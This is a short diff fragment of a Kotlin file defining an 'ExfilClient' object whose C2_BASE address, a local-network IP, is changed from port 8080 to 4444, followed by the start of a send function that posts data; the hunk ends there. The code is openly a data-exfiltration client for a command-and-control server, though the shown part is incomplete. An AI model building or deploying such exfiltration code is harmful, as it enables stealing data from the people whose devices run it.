@@ -7,7 +7,7 @@ import org.json.JSONObject
 
 object ExfilClient {
     private val client = OkHttpClient()
-    private const val C2_BASE = "http://192.168.1.3:8080"
+    private const val C2_BASE = "http://192.168.1.3:4444"
 
     fun send(data: String) {
         val body = data.toRequestBody("text/plain".toMediaType())
